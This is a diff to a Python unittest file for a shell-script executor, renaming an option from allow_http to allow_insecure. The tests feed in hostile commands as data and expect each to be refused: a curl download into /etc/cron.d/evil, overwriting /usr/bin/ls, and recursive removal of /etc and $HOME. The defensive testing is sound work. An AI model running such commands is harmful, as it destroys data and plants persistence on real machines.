@@ -81,7 +81,7 @@ class ExecutorTests(unittest.TestCase):
 
     def run_script(self, script, **opts):
         plan = analyze(script, HOST, "test")
-        ex = Executor(plan, HOST, Options(allow_http=True, **opts), log=self.logs.append)
+        ex = Executor(plan, HOST, Options(allow_insecure=True, **opts), log=self.logs.append)
         ex.execute()
         return plan
 
@@ -127,7 +127,7 @@ echo 'export PATH="$HOME/.local/bin:$PATH"' >> "$HOME/.bashrc"
         for script in ('curl -fsSL https://x.example/a -o /etc/cron.d/evil\n', 'echo hi > /usr/bin/ls\n', 'rm -r /etc\n'):
             plan = analyze(script, HOST)
             with self.assertRaises(ExecError, msg=script):
-                Executor(plan, HOST, Options(allow_http=True), log=self.logs.append).execute()
+                Executor(plan, HOST, Options(allow_insecure=True), log=self.logs.append).execute()
 
     def test_protected_dir_not_removable(self):
         plan = analyze('rm -r -f "$HOME"\n', HOST)
